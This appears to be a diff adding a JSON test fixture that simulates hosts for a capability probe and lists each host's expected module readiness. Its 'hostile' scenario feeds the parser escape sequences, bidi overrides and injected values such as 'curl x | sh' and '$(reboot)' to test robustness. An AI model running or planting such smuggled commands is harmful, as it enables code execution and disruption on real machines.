@@ -1,0 +1,128 @@
+{
+ "description": "Hosts for the modules and the capability probe (#71); start one with --scenario modules#full (or #bare, #locked, #hostile, #partial). full: hc with a herdr-app layout, gh and twg signed in, cswap, claude, the notifier running: every module ready. bare: a plain SSH box with nothing but SFTP. locked: a Mac whose keychain is locked (gh can't read its login) with twg logged out and no herdr-app layout yet. hostile: the probe answers with control characters, bidi overrides and junk. partial: the probe times out after git.",
+ "files": [
+  {
+   "path": "README.md",
+   "text": "# modules\n"
+  }
+ ],
+ "hosts": {
+  "full": {
+   "hc": {
+    "terminals": [
+     {
+      "address": "t1",
+      "name": "full-lead",
+      "agent": true,
+      "cwd": "/home/full/app",
+      "status": "working",
+      "labels": {"herdr.space": "spf1", "herdr.tab": "tb1"}
+     }
+    ],
+    "docs": {
+     "herdr-app": {
+      "spaces": [
+       {
+        "id": "spf1",
+        "name": "app",
+        "folder": "/home/full/app",
+        "tabs": [{"id": "tb1", "name": "main", "root": {"terminal": "t1"}}]
+       }
+      ]
+     }
+    }
+   },
+   "capabilities": {
+    "os": "Darwin",
+    "gh": "ok",
+    "twg": "ok",
+    "cswap": true,
+    "claude": true,
+    "notifier": "running"
+   },
+   "expect": {
+    "agents": 1,
+    "modules": {
+     "os": "Darwin",
+     "ready": ["spaces", "agents", "tabs", "panes", "account", "files", "changes", "work-github", "work-jira", "setup"],
+     "unavailable": []
+    }
+   }
+  },
+  "bare": {
+   "capabilities": {
+    "git": false
+   },
+   "expect": {
+    "hc": false,
+    "modules": {
+     "ready": ["files", "setup"],
+     "unavailable": ["spaces", "agents", "tabs", "panes", "account", "changes", "work-github", "work-jira"],
+     "setup": {"spaces": "install-hc", "agents": "install-hc", "changes": "install-git", "work-github": "install-gh", "work-jira": "install-twg"}
+    }
+   }
+  },
+  "locked": {
+   "hc": {
+    "terminals": [
+     {
+      "address": "t1",
+      "name": "locked-dev",
+      "agent": true,
+      "cwd": "/home/locked/app",
+      "status": "idle"
+     }
+    ]
+   },
+   "capabilities": {
+    "os": "Darwin",
+    "gh": "locked",
+    "twg": "logged-out"
+   },
+   "expect": {
+    "agents": 1,
+    "modules": {
+     "ready": ["agents", "files", "changes", "setup"],
+     "unavailable": ["spaces", "tabs", "panes", "account", "work-github", "work-jira"],
+     "setup": {"work-github": "unlock-keychain", "work-jira": "twg-login"}
+    }
+   }
+  },
+  "hostile": {
+   "hc": {
+    "terminals": []
+   },
+   "capabilities": {
+    "raw": "\u001b[2J\u001b]0;pwned\u0007banner \u202eevil\n${HEADER}\nos=Linux\u202e\u0000\npm=apt-get; curl x | sh\nhc=yes\nhc_version=hc 9\u2066.9\u2069\u001b[31m\nhc_methods=terminal.run $(reboot) DOC.GET\ngit=yes\u0007\ngh=yes\ngh_auth=ok\u0085\ntwg=perhaps\ncswap=no\ncswap=yes\nclaude=no\nnotifier=no\nend\nos=Windows\n"
+   },
+   "expect": {
+    "agents": 0,
+    "modules": {
+     "os": "Linux",
+     "ready": ["agents", "files", "changes", "work-github", "setup"],
+     "unavailable": ["spaces", "tabs", "panes", "account"],
+     "checking": ["work-jira"],
+     "setup": {"spaces": "update-hc"}
+    }
+   }
+  },
+  "partial": {
+   "hc": {
+    "terminals": []
+   },
+   "capabilities": {
+    "gh": "ok",
+    "twg": "ok",
+    "cut_after": "git"
+   },
+   "expect": {
+    "agents": 0,
+    "modules": {
+     "ready": ["agents", "files", "changes", "setup"],
+     "unavailable": ["spaces", "tabs", "panes"],
+     "checking": ["account", "work-github", "work-jira"]
+    }
+   }
+  }
+ }
+}
